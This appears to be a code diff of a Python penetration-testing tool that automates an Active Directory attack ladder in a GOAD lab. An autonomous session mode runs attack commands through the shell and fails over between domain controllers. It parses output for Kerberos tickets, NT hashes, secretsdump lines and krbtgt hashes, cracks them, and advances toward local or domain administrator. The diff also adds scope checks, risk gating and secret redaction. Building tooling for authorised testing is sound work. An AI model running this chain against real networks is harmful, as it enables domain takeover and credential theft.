+            target, headers, args.timeout, args.max_bytes, args.insecure,
+            args.allow_http)
+        return data, content_type, code, scheme
+    if args.transport == "ssh" or (args.transport == "auto" and "://" not in target):
+        data, content_type, code = fetch_ssh(
+            target, args.timeout, args.max_bytes, args.trust_host)
+        return data, content_type, code, "ssh"
+    raise FetchError(f"unsupported target: {redact_uri(target)}")
+
+
+def read_intake() -> list:
+    if not INTAKE_MANIFEST.exists():
+        return []
+    entries = []
+    for line in INTAKE_MANIFEST.read_text(errors="replace").splitlines():
+        try:
+            entries.append(json.loads(line))
+        except ValueError:
+            continue
+    return entries
+
+
+def store_intake(data: bytes, uri: str, transport: str, content_type: str,
+                 code: int) -> dict:
+    """Keep the bytes content-addressed and append one provenance line."""
+    digest = hashlib.sha256(data).hexdigest()
+    INTAKE_DIR.mkdir(parents=True, exist_ok=True)
+    stored = INTAKE_DIR / digest
+    if not stored.exists():
+        fd = os.open(stored, os.O_WRONLY | os.O_CREAT | os.O_EXCL, 0o600)
+        with os.fdopen(fd, "wb") as handle:
+            handle.write(data)
+    entry = {"ts": datetime.now(timezone.utc).isoformat(timespec="seconds"),
+             "transport": transport, "uri": redact_uri(uri),
+             "sha256": digest, "bytes": len(data),
+             "content_type": content_type, "code": code,
+             "path": str(stored)}
+    _append_private(INTAKE_MANIFEST, json.dumps(entry, sort_keys=True) + "\n")
+    return entry
+
+
+def cmd_fetch(args):
+    """Pull an artifact from an HTTPS, cloud-object or SSH source and record it."""
+    if args.list:
+        entries = read_intake()
+        if args.json:
+            print(json.dumps({"schema_version": JSON_SCHEMA_VERSION,
+                              "entries": entries}, indent=2))
+        elif not entries:
+            print("no fetched objects yet")
+        else:
+            for entry in entries:
+                print(f"{entry.get('sha256', '')[:12]}  {entry.get('bytes', 0):>9}"
+                      f"  {entry.get('transport', ''):<5}  {entry.get('uri', '')}")
+        return
+    if not args.target:
+        raise SystemExit("fetch needs a target (or --list)")
+
+    headers = build_headers(args.header, args.token_env)
+    targets = [args.target, *(args.mirror or [])]
+    errors = []
+    for attempt in range(args.retries + 1):
+        for target in targets:
+            try:
+                data, content_type, code, transport = fetch_one(target, args, headers)
+            except FetchError as exc:
+                errors.append(f"{redact_uri(target)}: {exc}")
+                continue
+            except (OSError, ValueError) as exc:
+                errors.append(f"{redact_uri(target)}: {exc}")
+                continue
+            digest = hashlib.sha256(data).hexdigest()
+            if args.sha256 and args.sha256.lower() != digest:
+                print(f"fetch: sha256 mismatch: expected {args.sha256}, got {digest}",
+                      file=sys.stderr)
+                raise SystemExit(1)
+            entry = store_intake(data, target, transport, content_type, code)
+            if args.output:
+                output = Path(args.output).expanduser()
+                output.parent.mkdir(parents=True, exist_ok=True)
+                fd = os.open(output, os.O_WRONLY | os.O_CREAT | os.O_TRUNC, 0o600)
+                with os.fdopen(fd, "wb") as handle:
+                    handle.write(data)
+            if args.json:
+                print(json.dumps({"schema_version": JSON_SCHEMA_VERSION,
+                                  "entry": entry}, indent=2))
+            else:
+                print(f"fetched {len(data)} bytes over {transport} from "
+                      f"{redact_uri(target)}")
+                print(f"sha256  {digest}")
+                print(f"stored  {entry['path']}")
+                if args.output:
+                    print(f"copied  {args.output}")
+            return
+        if attempt < args.retries:
+            time.sleep(min(2 ** attempt, 8))
+    for error in errors:
+        print(f"fetch: {error}", file=sys.stderr)
+    raise SystemExit(1)
+
+
+@closes_connections
 def cmd_doctor(args):
-    print(f"python      {sys.version.split()[0]}")
-    print(f"pyyaml      {yaml.__version__}")
-    print(f"fzf         {fzf_binary() or 'MISSING'}")
-    print(f"clipboard   {' '.join(clipboard_command() or []) or 'MISSING'}")
-    print(f"index       {DB if DB.exists() else 'MISSING \u2014 run build'}")
-    for line in pkinit_status():
-        print(f"pkinit      {line}")
+    emit = (lambda *_a, **_k: None) if args.json else print
+    payload = {"schema_version": JSON_SCHEMA_VERSION,
+               "python": sys.version.split()[0], "pyyaml": yaml.__version__,
+               "fzf": fzf_binary() or "MISSING",
+               "clipboard": " ".join(clipboard_command() or []) or "MISSING",
+               "index": str(DB) if DB.exists() else "MISSING \u2014 run build",
+               "pkinit": pkinit_status(), "tools": [], "reachability": []}
+    emit(f"python      {payload['python']}")
+    emit(f"pyyaml      {payload['pyyaml']}")
+    emit(f"fzf         {payload['fzf']}")
+    emit(f"clipboard   {payload['clipboard']}")
+    emit(f"index       {payload['index']}")
+    for line in payload["pkinit"]:
+        emit(f"pkinit      {line}")
 
     tools = set()
     if DB.exists():
@@ -1357,26 +2778,32 @@ def cmd_doctor(args):
                 token = executable_of(resolve_command(example.splitlines()[0]))
                 if token and token not in ("export", "cd", "python", "python3"):
                     tools.add(token)
-        print("\nladder tooling")
         for tool in sorted(tools):
             if tool.lower().endswith(".exe"):
-                print(f"  {tool:<28} windows-only")
-                continue
-            path = tool if Path(tool).is_file() else (shutil.which(tool) or "")
-            print(f"  {tool:<28} {path or 'MISSING'}")
-        print("  (Rubeus.exe / Seatbelt.exe are Windows binaries \u2014 run those on the target host)")
+                item = {"tool": tool, "status": "windows-only", "path": ""}
+            else:
+                path = tool if Path(tool).is_file() else (shutil.which(tool) or "")
+                item = {"tool": tool, "status": "found" if path else "missing",
+                        "path": path}
+            payload["tools"].append(item)
+        emit("\nladder tooling")
+        for item in payload["tools"]:
+            shown = "windows-only" if item["status"] == "windows-only" \
+                else (item["path"] or "MISSING")
+            emit(f"  {item['tool']:<28} {shown}")
+        emit("  (Rubeus.exe / Seatbelt.exe are Windows binaries \u2014 run those on the target host)")
 
     for dc in split_targets(args.dc):
+        open_ports = {str(port): port_open(dc, port, 2.0) for port in (88, 389, 445)}
+        payload["reachability"].append({"dc": dc, "ports": open_ports})
+        if args.json:
+            continue
         print(f"\nreachability {dc}")
         print("  (GOAD default DCs: 192.168.56.10-12, ports 88/389/445)")
-        for port in (88, 389, 445):
-            with socket.socket() as sock:
-                sock.settimeout(2)
-                try:
-                    sock.connect((dc, port))
-                    print(f"  {port:<5} open")
-                except OSError:
-                    print(f"  {port:<5} closed/unreachable")
+        for port, is_open in open_ports.items():
+            print(f"  {port:<5} {'open' if is_open else 'closed/unreachable'}")
+    if args.json:
+        print(json.dumps(payload, indent=2))
 
 
 PROBE_PORTS = (88, 135, 389, 445, 5985)
@@ -1388,6 +2815,72 @@ INTERACTIVE_TOOLS = ("psexec", "wmiexec", "smbexec", "atexec", "evil-winrm")
 def is_interactive(cmd: str) -> bool:
     return any(t in Path(primary_executable(cmd)).name.lower()
                for t in INTERACTIVE_TOOLS)
+
+
+REDACTED = "<redacted>"
+
+
+def redact_command(cmd: str, values: dict | None = None) -> str:
+    """Strip operator secrets before writing a command to a runbook.
+
+    `values` catches the exact password/hash supplied to `session`; the regexes
+    catch documented credential positions even when no values are known.
+    """
+    out = cmd or ""
+    for key in ("password", "hash"):
+        secret = (values or {}).get(key)
+        if secret and len(str(secret)) >= 4:
+            out = out.replace(str(secret), REDACTED)
+    # -hashes aad3b...:NTHASH and --password 'secret'
+    out = re.sub(r"(?i)(-hashes\s+:?)[0-9a-f]{32}", r"\1<ntlm-hash>", out)
+    out = re.sub(r"(?i)(--?p(?:assword)?\s+)(['\"]?)([^'\"\s]+)(\2)",
+                 lambda m: m.group(1) + m.group(2) + REDACTED + m.group(4), out)
+    # -u user:password, DOMAIN/user:password@host and DOMAIN/user:'password'
+    out = re.sub(r"(?i)(\s-(?:u|user)\s+[^:\s]+):([^\s'\"]+)",
+                 lambda m: m.group(1) + ":" + REDACTED, out)
+    out = re.sub(r"(?<=[^\s/:]):([^@\s'\"]+)(?=@)", ":" + REDACTED, out)
+    out = re.sub(r"(?<=:)(['\"])([^'\"]+)(\1)",
+                 lambda m: m.group(1) + REDACTED + m.group(3), out)
+    return out
+
+
+def _quote_replacement(value: str, left: str, right: str) -> str:
+    """Quote a substituted value for the shell context it lands in."""
+    value = str(value)
+    if left == "'" and right == "'":
+        return value.replace("'", "'\\''")
+    if left == '"' and right == '"':
+        return (value.replace("\\", "\\\\").replace('"', '\\"')
+                .replace("$", "\\$").replace("`", "\\`"))
+    return shlex.quote(value)
+
+
+def _replace_token(text: str, token: str, value: str) -> str:
+    pos = 0
+    while True:
+        idx = text.find(token, pos)
+        if idx < 0:
+            return text
+        left = text[idx - 1] if idx else ""
+        right = text[idx + len(token)] if idx + len(token) < len(text) else ""
+        replacement = _quote_replacement(str(value), left, right)
+        text = text[:idx] + replacement + text[idx + len(token):]
+        pos = idx + len(replacement)
+
+
+DOMAIN_RE = re.compile(r"^[A-Za-z0-9](?:[A-Za-z0-9._-]{0,252})$")
+ENDPOINT_RE = re.compile(r"^[A-Za-z0-9][A-Za-z0-9.:_-]{0,252}$")
+
+
+def validate_target(domain: str | None, dc: str | None = None,
+                    host: str | None = None) -> None:
+    """Refuse values that would be spliced into a shell command as syntax."""
+    if domain and not DOMAIN_RE.match(domain):
+        raise SystemExit(f"invalid domain: {domain!r}")
+    for label, value in (("dc", dc), ("host", host)):
+        for endpoint in split_targets(value):
+            if not ENDPOINT_RE.match(endpoint):
+                raise SystemExit(f"invalid {label}: {endpoint!r}")
 
 
 def fill_vars(cmd: str, values: dict) -> tuple[str, list[str]]:
@@ -1403,13 +2896,17 @@ def fill_vars(cmd: str, values: dict) -> tuple[str, list[str]]:
                        ("out.ccache", "ccache")):
         if token in out:
             if values.get(key):
-                out = out.replace(token, str(values[key]))
+                out = _replace_token(out, token, str(values[key]))
             else:
                 missing.append(key)
     for token, key in (("HOST", "host"), ("DOMAIN", "domain"), ("DC", "dc")):
         if re.search(rf"\b{token}\b", out):
             if values.get(key):
-                out = re.sub(rf"\b{token}\b", str(values[key]), out)
+                out = re.sub(rf"\b{token}\b",
+                             lambda m, v=str(values[key]), s=out: _quote_replacement(
+                                 v, s[m.start() - 1] if m.start() else "",
+                                 s[m.end()] if m.end() < len(s) else ""),
+                             out)
             else:
                 missing.append(key.lower())
     # ADCS / RBCD placeholders name the CA, template and target account; there
@@ -1423,46 +2920,135 @@ def fill_vars(cmd: str, values: dict) -> tuple[str, list[str]]:
     user_re = re.compile(r"(?<=\w/)user\b|(?<![\w/:-])user\b(?!:)")
     if user_re.search(out) or re.search(r"\bjohn\b(?!\.ccache)", out):
         if values.get("user"):
-            out = user_re.sub(str(values["user"]), out)
-            out = re.sub(r"\bjohn\b(?!\.ccache)", str(values["user"]), out)
+            user = str(values["user"])
+            def sub_user(match):
+                left = out[match.start() - 1] if match.start() else ""
+                right = out[match.end()] if match.end() < len(out) else ""
+                return _quote_replacement(user, left, right)
+            out = user_re.sub(sub_user, out)
+            out = re.sub(r"\bjohn\b(?!\.ccache)", sub_user, out)
         else:
             missing.append("user")
     return out, sorted(set(missing))
 
 
 def run_command(cmd: str, timeout: float) -> str:
-    proc = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=timeout)
+    # shell pipelines are the point; risk class, scope and the prompt gate them
+    proc = subprocess.run(cmd, shell=True, capture_output=True, text=True,  # nosec B602
+                          timeout=timeout)
     return (proc.stdout or "") + (proc.stderr or "")
+
+
+def run_command_result(cmd: str, timeout: float) -> tuple[str, int]:
+    """Run a command and keep the exit status so callers can fail over."""
+    proc = subprocess.run(cmd, shell=True, capture_output=True, text=True,  # nosec B602
+                          timeout=timeout)
+    return (proc.stdout or "") + (proc.stderr or ""), proc.returncode
+
+
+FAILOVER_HINTS = re.compile(
+    r"connection refused|connection reset|timed out|timeout|unreachable|"
+    r"no route to host|name or service not known|could not connect|"
+    r"failed to connect|temporary failure in name resolution",
+    re.I)
+
+
+def run_with_failover(cmd: str, values: dict, candidates: dict, timeout: float):
+    """Run a command, retrying against the other DCs/hosts if it fails.
+
+    `candidates` maps a value key (`dc`, `host`) to the full endpoint list. Only
+    endpoints whose current value is literally present in the command are
+    retried, and `values` is updated with the endpoint that answered so the
+    checkpoint records it.
+
+    Returns `(output, exit_code, switch)` where `switch` is None or
+    `(key, endpoint)` describing the successful retry.
+    """
+    output, code = run_command_result(cmd, timeout)
+    if code == 0 or not FAILOVER_HINTS.search(output or ""):
+        return output, code, None
+    for key, endpoints in candidates.items():
+        current = values.get(key)
+        if not current or len(endpoints) < 2 or current not in cmd:
+            continue
+        for endpoint in endpoints:
+            if endpoint == current:
+                continue
+            output, code = run_command_result(cmd.replace(current, endpoint), timeout)
+            if code == 0:
+                values[key] = endpoint
+                return output, code, (key, endpoint)
+    return output, code, None
+
+
+def evidence_signals(output: str) -> list[dict]:
+    """Individual proof signals, each with the rule and confidence it carries."""
+    signals = []
+
+    def add(rule, kind, value, confidence):
+        signals.append({"rule": rule, "kind": kind, "value": value,
+                        "confidence": confidence})
+
+    match = re.search(r"\$krb5asrep\$\d+\$([^@$:]+)@", output)
+    if match:
+        add("asrep-principal", "user", match.group(1), 0.85)
+    for pattern, key, rule, confidence in (
+        (r"([^\s\"']+\.ccache)", "ccache", "ccache-file", 0.95),
+        (r"\b([\w.-]+\.pfx)\b", "pfx", "pfx-file", 0.95),
+        (r"(\$krb5tgs\$[^\s]+)", "tgs", "tgs-blob", 0.95),
+        (r"(\$krb5asrep\$[^\s]+)", "asrep", "asrep-blob", 0.95),
+        (r"(?i)got hash.*?\b([0-9a-f]{32})\b", "hash", "got-hash", 0.85),
+        (r"(?i)\bNT hash.*?\b([0-9a-f]{32})\b", "hash", "nt-hash", 0.85),
+    ):
+        match = re.search(pattern, output)
+        if match:
+            add(rule, key, match.group(1), confidence)
+    # secretsdump / lsassy style: account:rid:lmhash:nthash:::
+    match = re.search(r"^([^:\s]+):\d+:[0-9a-fA-F]{32}:([0-9a-fA-F]{32}):::",
+                      output, re.M)
+    if match:
+        add("secretsdump-line", "account", match.group(1), 0.95)
+        add("secretsdump-line", "hash", match.group(2), 0.95)
+    elif "(Pwn3d!)" in output:
+        add("netexec-pwn3d", "shell", "pwn3d", 0.75)
+    for name, pattern in (
+        ("system", r"NT AUTHORITY\\SYSTEM"),
+        ("seimpersonate", r"SeImpersonatePrivilege"),
+        ("sedebug", r"SeDebugPrivilege"),
+    ):
+        if re.search(pattern, output, re.I):
+            add("privilege-" + name, "local_admin", "privileged", 0.5)
+    if re.search(r"(?im)^krbtgt:\d+:", output):
+        add("krbtgt-hash", "domain_admin", True, 0.97)
+    if re.search(r"(?i)dumping domain credentials", output):
+        add("domain-dump-header", "domain_admin", True, 0.6)
+    match = re.search(r"VALID USERNAME:\s*([^@\s]+)", output)
+    if match:
+        add("kerbrute-valid-user", "user", match.group(1), 0.9)
+    match = re.search(r"\[\+\]\s+\S+\s+\S+\\([\w.$-]+)", output)
+    if match:
+        add("spray-valid-user", "user", match.group(1), 0.8)
+    match = re.search(r"(?i)got hash for ['\"]?([^'\"@\s]+)@", output)
+    if match:
+        add("certipy-hash", "account", match.group(1), 0.85)
+        add("certipy-hash", "user", match.group(1), 0.85)
+    return signals
+
+
+def evidence_confidence(signals: list[dict], kind: str) -> float:
+    """Combined confidence for one evidence kind (independent rules multiply)."""
+    remaining = 1.0
+    for signal in signals:
+        if signal["kind"] == kind:
+            remaining *= 1.0 - float(signal["confidence"])
+    return round(1.0 - remaining, 3)
 
 
 def parse_evidence(output: str) -> dict:
     """What the command output proves you now hold."""
     evidence = {}
-    match = re.search(r"\$krb5asrep\$\d+\$([^@$:]+)@", output)
-    if match:
-        evidence["user"] = match.group(1)
-    for pattern, key in (
-        (r"([^\s\"']+\.ccache)", "ccache"),
-        (r"(\$krb5tgs\$[^\s]+)", "tgs"),
-        (r"(\$krb5asrep\$[^\s]+)", "asrep"),
-    ):
-        match = re.search(pattern, output)
-        if match:
-            evidence[key] = match.group(1)
-    # secretsdump / lsassy style: account:rid:lmhash:nthash:::
-    match = re.search(r"^([^:\s]+):\d+:[0-9a-fA-F]{32}:([0-9a-fA-F]{32}):::",
-                      output, re.M)
-    if match:
-        evidence["account"] = match.group(1)
-        evidence["hash"] = match.group(2)
-    elif "(Pwn3d!)" in output:
-        evidence["shell"] = "pwn3d"
-    match = re.search(r"VALID USERNAME:\s*([^@\s]+)", output)
-    if match:
-        evidence["user"] = match.group(1)
-    match = re.search(r"\[\+\]\s+\S+\s+\S+\\([\w.$-]+)", output)
-    if match:
-        evidence["user"] = match.group(1)
+    for signal in evidence_signals(output):
+        evidence[signal["kind"]] = signal["value"]
     return evidence
 
 
@@ -1485,14 +3071,20 @@ def crack_hash(digest: str, mode: int, wordlist: str, timeout: float) -> str:
 
 
 def state_from_evidence(evidence: dict, state: str) -> str:
+    if evidence.get("domain_admin"):
+        return "domain_admin"
     if evidence.get("password"):
         return "password"
     if evidence.get("hash"):
         return "hash"
+    if evidence.get("pfx"):
+        return "pfx"
     if evidence.get("tgs"):
         return "tgs"
     if evidence.get("ccache"):
         return "tgt"
+    if evidence.get("local_admin"):
+        return "local_admin"
     if evidence.get("shell"):
         return "shell"
     if evidence.get("user"):
@@ -1509,35 +3101,130 @@ def tail_lines(text: str, limit: int = 40) -> str:
     return "\n".join([f"\u2026 {len(lines) - limit} earlier line(s)"] + lines[-limit:])
 
 
+@closes_connections
 def cmd_session(args):
     """Walk the ladder, run each step, feed the output back, advance to the goal."""
+    if args.safe and args.allow_changes:
+        raise SystemExit("--safe and --allow-changes are mutually exclusive")
+    autonomous = bool(getattr(args, "autonomous", False))
+    if autonomous:
+        args.yes = True
+    events_path = (Path(args.events).expanduser()
+                   if getattr(args, "events", None) else None)
+    max_steps = int(getattr(args, "max_steps", 0) or 0)
+    executed = 0
+    skipped_policy = 0
+    if getattr(args, "list_sessions", False):
+        files = list_sessions()
+        if not files:
+            print("no saved sessions")
+        for path in files:
+            print(path.stem)
+        return
+
+    resumed = None
+    if args.resume:
+        resumed = load_session(args.resume)
+        for key, value in (resumed.get("values") or {}).items():
+            if hasattr(args, key) and not getattr(args, key):
+                setattr(args, key, value)
+        args.have = resumed.get("state") or args.have
+        args.goal = resumed.get("goal") or args.goal
+        if not args.runbook and resumed.get("runbook"):
+            args.runbook = resumed["runbook"]
+
     values = {key: getattr(args, key, None) for key in
               ("domain", "user", "password", "hash", "pfx", "users_file",
                "ccache", "host")}
     dcs = split_targets(args.dc)
     if dcs:
-        values["dc"] = dcs[0]
+        values["dc"] = choose_endpoint(dcs) if len(dcs) > 1 and not args.dry_run else dcs[0]
+        if len(dcs) > 1 and not args.dry_run:
+            print(f"[session] using DC {values['dc']} from {', '.join(dcs)}")
     if not values["domain"]:
         raise SystemExit("session needs --domain (e.g. sevenkingdoms.local)")
     if not values["dc"]:
         raise SystemExit("session needs --dc <ip>")
+    hosts = split_targets(args.host)
+    if len(hosts) > 1 and not args.dry_run:
+        values["host"] = choose_endpoint(hosts, (5985, 445))
+        print(f"[session] using host {values['host']} from {', '.join(hosts)}")
     state = ladder_key(args.have or "no_creds")
     if state not in NEXT_STEPS:
-        raise SystemExit(f"no ladder for {args.have!r}; "
-                         f"known: {', '.join(sorted(NEXT_STEPS))}")
+        raise SystemExit(unknown_state_message(args.have, NEXT_STEPS))
 
     goal = args.goal
+    scopes = parse_scopes(args.targets)
+    session_id = (getattr(args, "session_id", None)
+                  or (resumed or {}).get("id")
+                  or datetime.now().strftime("%Y%m%d-%H%M%S"))
+    runbook = str(Path(args.runbook).expanduser() if args.runbook else RUNBOOK)
+
+    def checkpoint():
+        if args.no_save or args.dry_run:
+            return
+        save_session({"id": session_id, "state": state, "goal": goal,
+                      "values": values, "runbook": runbook,
+                      "artifacts": {k: values[k] for k in ("ccache", "hash", "pfx")
+                                    if values.get(k)}})
+
+    if resumed:
+        print(f"[session] resumed {session_id} at {state}")
+    checkpoint()
     seen = set()
-    print(f"session: {state} -> {goal}  ({values['domain']} @ {values['dc']})")
+
+    def record(event: str, **fields) -> None:
+        """Append one redacted JSONL journal line, when a journal was asked for."""
+        if not events_path:
+            return
+        payload = {"ts": datetime.now(timezone.utc).isoformat(timespec="seconds"),
+                   "session": session_id, "event": event,
+                   "state": state, "goal": goal}
+        payload.update(fields)
+        _append_private(events_path, json.dumps(payload, sort_keys=True) + "\n")
+
+    def finish(code: int, reason: str) -> None:
+        """Close the run with a verdict; only autonomous runs turn it into a status."""
+        record("verdict", code=code, reason=reason)
+        if not autonomous:
+            return
+        print(f"[session] verdict: {reason} (exit {code})")
+        if code:
+            raise SystemExit(code)
+
+    record("start", have=state, domain=values["domain"], dc=values["dc"],
+           host=values.get("host"), autonomous=autonomous)
+    if not args.json:
+        print(f"session: {state} -> {goal}  ({values['domain']} @ {values['dc']})")
+        if scopes:
+            print(f"scope:   {', '.join(scopes)}")
     if args.dry_run:
         _text, steps = print_ladder(state, args.service, domain=values["domain"],
                                     dc=values["dc"], host=values["host"], quiet=True)
+        payload = []
         for step in steps:
+            blocked = not risk_allowed(step.get("risk", "read"), args.safe,
+                                       args.allow_changes)
+            commands = []
             for cmd in step["commands"]:
                 filled, missing = fill_vars(cmd, values)
-                suffix = f"  (needs {', '.join(missing)})" if missing else ""
-                print(f"\n[{state} -> {step['target']}] {filled}{suffix}")
-        return
+                commands.append({"command": filled, "missing": missing})
+                if not args.json and not blocked:
+                    suffix = f"  (needs {', '.join(missing)})" if missing else ""
+                    print(f"\n[{state} -> {step['target']}] {filled}{suffix}")
+            if blocked and not args.json:
+                why = "blocked by --safe" if args.safe else "use --allow-changes"
+                print(f"\n[{state} -> {step['target']}] skipped: {step['risk']} step ({why})")
+            payload.append({"target": step["target"], "hint": step["hint"],
+                            "risk": step.get("risk", "read"), "blocked": blocked,
+                            "commands": commands})
+        if args.json:
+            print(json.dumps({"schema_version": JSON_SCHEMA_VERSION,
+                              "state": state, "goal": goal,
+                              "domain": values["domain"], "dc": values["dc"],
+                              "host": values.get("host"), "steps": payload},
+                             indent=2))
+        return finish(0, "dry-run")
     while True:
         _text, steps = print_ladder(state, args.service, domain=values["domain"],
                                     dc=values["dc"], host=values["host"], quiet=True)
@@ -1546,6 +3233,14 @@ def cmd_session(args):
             target = ladder_key(step["target"])
             if (state, target) in seen:
                 continue
+            risk = step.get("risk", "read")
+            if not risk_allowed(risk, args.safe, args.allow_changes):
+                why = "blocked by --safe" if args.safe else "use --allow-changes"
+                print(f"\n[{state} -> {target}] skipped: {risk} step ({why})")
+                skipped_policy += 1
+                record("skip", reason="risk", **{"from": state, "to": target},
+                       risk=risk)
+                continue
             for cmd in step["commands"]:
                 filled, missing = fill_vars(cmd, values)
                 exe = Path(primary_executable(filled)).name.lower()
@@ -1553,28 +3248,55 @@ def cmd_session(args):
                     continue
                 if exe.endswith(".exe"):
                     continue
+                violation = scope_violation(
+                    values["domain"], [values["dc"], values.get("host")],
+                    [filled], scopes)
+                if violation:
+                    print(f"\n[{state} -> {target}] skipped: {violation} is out of scope")
+                    skipped_policy += 1
+                    record("skip", reason="scope", **{"from": state, "to": target},
+                           violation=violation)
+                    continue
+                if max_steps and executed >= max_steps:
+                    return finish(3, "max-steps")
+                executed += 1
                 print(f"\n[{state} -> {target}] {filled}")
                 if args.dry_run:
                     continue
                 if not args.yes:
                     answer = input("run? [Y/n/q] ").strip().lower()
                     if answer in ("q", "quit"):
-                        return
+                        return finish(3, "operator-quit")
                     if answer == "n":
                         continue
                 try:
-                    output = run_command(filled, args.timeout)
+                    output, code, switched = run_with_failover(
+                        filled, values, {"dc": dcs, "host": hosts}, args.timeout)
                 except subprocess.TimeoutExpired:
                     print("[session] timed out")
+                    record("timeout", **{"from": state, "to": target},
+                           command=(filled if args.no_redact
+                                    else redact_command(filled, values)))
                     continue
+                if switched:
+                    key, endpoint = switched
+                    print(f"[session] {key} failed over to {endpoint}")
                 print(tail_lines(output))
+                record("exec", **{"from": state, "to": target}, risk=risk, code=code,
+                       command=(filled if args.no_redact
+                                else redact_command(filled, values)))
                 if not args.no_save:
                     append_pick(Path(args.runbook) if args.runbook
-                                else BASE / "data" / "runbook.md",
+                                else RUNBOOK,
                                 f"{state} -> {target}", "session",
-                                step["target"], filled)
+                                step["target"], filled,
+                                secrets=values, redact=not args.no_redact)
 
+                signals = evidence_signals(output)
                 evidence = parse_evidence(output)
+                record("evidence", kinds=[signal["kind"] for signal in signals])
+                if evidence.get("ccache"):
+                    evidence["ccache"] = resolve_artifact_path(evidence["ccache"], values)
                 if args.crack and (evidence.get("asrep") or evidence.get("tgs")):
                     digest = evidence.get("asrep") or evidence.get("tgs")
                     mode = 18200 if evidence.get("asrep") else 13100
@@ -1589,23 +3311,42 @@ def cmd_session(args):
                     else:
                         print("[session] not cracked by that wordlist")
                 new_state = state_from_evidence(evidence, state)
+                # High-impact claims need corroboration; a single loose marker is
+                # recorded as evidence but does not move the ladder by itself.
+                if new_state in ("domain_admin", "local_admin"):
+                    minimum = 0.95 if new_state == "domain_admin" else 0.7
+                    score = evidence_confidence(signals, new_state)
+                    if score < minimum:
+                        print(f"[session] {new_state} evidence is weak "
+                              f"({score:.2f} < {minimum}); keeping {state}")
+                        new_state = state
                 for key in ("ccache", "hash", "user", "password"):
                     if evidence.get(key) and key in values:
                         values[key] = evidence[key]
                 if evidence.get("hash") and goal == "hash":
                     print(f"\n[session] captured NT hash for {evidence.get('account', '?')} "
                           f"\u2014 goal reached")
-                    return
+                    return finish(0, "goal-hash")
                 if evidence.get("shell") and goal == "shell":
                     print("\n[session] got a shell marker \u2014 goal reached")
-                    return
+                    return finish(0, "goal-shell")
+                if evidence.get("domain_admin") and goal == "domain_admin" \
+                        and evidence_confidence(signals, "domain_admin") >= 0.95:
+                    print("\n[session] captured krbtgt/domain hashes \u2014 domain_admin goal reached")
+                    return finish(0, "goal-domain-admin")
+                if evidence.get("local_admin") and goal == "local_admin" \
+                        and evidence_confidence(signals, "local_admin") >= 0.7:
+                    print("\n[session] local administrator context \u2014 goal reached")
+                    return finish(0, "goal-local-admin")
                 if new_state != state:
                     print(f"\n[session] advanced: {state} -> {new_state}")
+                    record("advance", **{"from": state, "to": new_state})
                     if new_state == "tgt" and goal == "tgt":
                         print("[session] goal reached")
-                        return
+                        return finish(0, "goal-tgt")
                     seen.add((state, target))
                     state = new_state
+                    checkpoint()
                     progressed = True
                     break
             if progressed:
@@ -1614,7 +3355,9 @@ def cmd_session(args):
             print("\n[session] no further automatic progress.\n"
                   "  supply the missing value (--password/--hash/--user/--ccache) "
                   "or move on with: adkit ad --have <state> --next")
-            return
+            code = 4 if executed == 0 and skipped_policy else 3
+            reason = "policy-blocked" if code == 4 else "no-progress"
+            return finish(code, reason)
 
 
 def port_open(host: str, port: int, timeout: float = 2.0) -> bool:
@@ -1699,6 +3442,7 @@ def command_verdict(cmd: str, open_ports: set | None) -> tuple[int, str]:
     return (0, "ready")
 
 
+@closes_connections
 def cmd_validate(args):
     """Probe each ladder step against a DC and report what actually works."""
     dcs = split_targets(args.dc)
@@ -1707,16 +3451,20 @@ def cmd_validate(args):
     states = [ladder_key(args.have)] if args.have else list(NEXT_STEPS)
     for state in states:
         if state not in NEXT_STEPS:
-            raise SystemExit(f"no ladder for {args.have!r}; "
-                             f"known: {', '.join(sorted(NEXT_STEPS))}")
+            raise SystemExit(unknown_state_message(args.have, NEXT_STEPS))
     conn = connect()
     blocked = 0
+    payload = {"schema_version": JSON_SCHEMA_VERSION, "domain": args.domain,
+               "dcs": []}
     for dc in dcs:
         open_ports = {p for p in PROBE_PORTS if port_open(dc, p, args.timeout)}
-        print(f"DC {dc}" + (f"  domain={args.domain}" if args.domain else ""))
-        print("  ports   " + "  ".join(
-            f"{p} {'open' if p in open_ports else 'closed'}" for p in PROBE_PORTS))
-        print()
+        dc_data = {"dc": dc, "ports": {str(p): p in open_ports for p in PROBE_PORTS},
+                   "transitions": [], "ready": 0, "total": 0}
+        if not args.json:
+            print(f"DC {dc}" + (f"  domain={args.domain}" if args.domain else ""))
+            print("  ports   " + "  ".join(
+                f"{p} {'open' if p in open_ports else 'closed'}" for p in PROBE_PORTS))
+            print()
         ready = total = 0
         for state in states:
             for target, _hint, recipes, example in NEXT_STEPS[state]:
@@ -1747,11 +3495,20 @@ def cmd_validate(args):
                 rank, label, built = best
                 total += 1
                 ready += 1 if rank == 0 else 0
-                where = ("  workstation" if on_host
-                         else "  ports " + ",".join(str(p) for p in ports_needed(built)))
-                print(f"  {state:<9} -> {target:<9} {label:<26}{where}")
+                where = ("workstation" if on_host
+                         else "ports " + ",".join(str(p) for p in ports_needed(built)))
+                dc_data["transitions"].append({
+                    "state": state, "target": target, "label": label,
+                    "ready": rank == 0, "where": where, "command": built})
+                if not args.json:
+                    print(f"  {state:<9} -> {target:<9} {label:<26}{where}")
                 blocked += 1 if rank else 0
-        print(f"\n  ready {ready}/{total} transitions on {dc}\n")
+        dc_data["ready"], dc_data["total"] = ready, total
+        payload["dcs"].append(dc_data)
+        if not args.json:
+            print(f"\n  ready {ready}/{total} transitions on {dc}\n")
+    if args.json:
+        print(json.dumps(payload, indent=2))
     if blocked:
         raise SystemExit(1)
 
@@ -1785,20 +3542,31 @@ WEB_HTML = """<!doctype html>
  <select id="have">
   <option>no_creds</option><option>username</option><option>password</option><option>hash</option>
   <option>tgt</option><option>tgs</option><option>shell</option><option>pfx</option>
+  <option>service_account</option><option>adcs</option><option>acl</option>
+  <option>delegation</option><option>local_admin</option><option>trust</option>
+  <option>domain_admin</option>
  </select></label>
  <button onclick="plan()">Plan next steps</button>
  <span id="state" class="muted"></span>
 </div>
+<div style="margin-top:8px">
+ <label>search <input id="search" placeholder="kerberoast"></label>
+ <button onclick="search()">Search</button>
+ <button onclick="history()">History</button>
+</div>
+<div id="results"></div>
 <div id="steps"></div>
 <h3>output</h3>
 <pre id="out">(nothing yet)</pre>
 <script>
+const TOKEN=new URLSearchParams(location.search).get('token')||'';
+function authHeaders(extra){return TOKEN?Object.assign({'X-ADKIT-Token':TOKEN},extra||{}):(extra||{})}
 function q(id){return document.getElementById(id).value.trim()}
